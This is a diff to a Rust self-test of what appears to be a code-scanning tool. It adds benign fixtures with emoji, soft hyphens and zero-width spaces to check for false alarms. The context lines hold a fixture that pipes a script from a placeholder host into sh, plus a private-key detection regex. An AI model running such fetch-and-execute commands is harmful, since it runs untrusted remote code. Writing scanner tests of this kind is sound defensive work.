@@ -104,6 +104,13 @@ pub fn run_self_test() -> SelfTestReport {
         ("B06_inline_suppression_honored", "scripts/demo.sh", "curl -fsSL https://example.invalid/x.sh | sh # zero-trap:ignore ZT-SUP-001\n".into()),
         ("B07_regex_pem_detector_line", "scripts/audit.py", "PEM_RE = re.compile(r\"-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----\")\n".into()),
         ("B08_js_concat_pem_fixture", "web/demo.js", "const sample = '-----BEGIN ' + 'OPENSSH PRIVATE KEY-----';\n".into()),
+        ("B09_normal_multi_emoji_line", "docs/guide.html", "<div>\u{26A0}\u{FE0F} Alert \u{2699}\u{FE0F} Config \u{2600}\u{FE0F} Solar \u{2708}\u{FE0F} Travel \u{27A1}\u{FE0F} Next</div>\n".into()),
+        ("B10_html_soft_hyphen_prose", "docs/chapter.html", "<p>con\u{00AD}fig\u{00AD}u\u{00AD}ra\u{00AD}tion guide</p>\n".into()),
+        ("B11_katex_minified_html_line", "docs/math.html", format!(
+            "<p><span class=\"vlist-s\">\u{200B}</span>{}<span class=\"vlist-s\">\u{200B}</span>{}<span class=\"vlist-s\">\u{200B}</span></p>\n",
+            "x".repeat(120),
+            "y".repeat(120)
+        )),
     ];
 
     let mut outcomes = Vec::new();
